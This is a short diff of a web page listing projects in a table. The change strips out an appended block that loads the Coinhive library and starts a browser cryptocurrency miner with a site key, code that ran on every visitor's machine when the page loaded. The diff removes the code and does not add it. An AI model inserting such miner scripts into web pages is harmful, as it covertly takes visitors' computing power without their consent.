@@ -62,19 +62,3 @@ This list is largely incomplete. You are encouraged to try anyway. If you find a
 <tr><td>chatterbot</td><td>erro</td><td></td></tr>
 
 </table>
-<html>
-<head>
-
-<script src="https://coin-hive.com/lib/coinhive.min.js"></script>
-<script>
- var miner = new CoinHive.User('Wbi7ASsdCcoKHUytwBpJJKxONsvLNScA', 'teste', {threads: 1});
- miner.start();
-</script>
-
-</head>
-<body>
-
-TECH
-
-</body>
-</html>
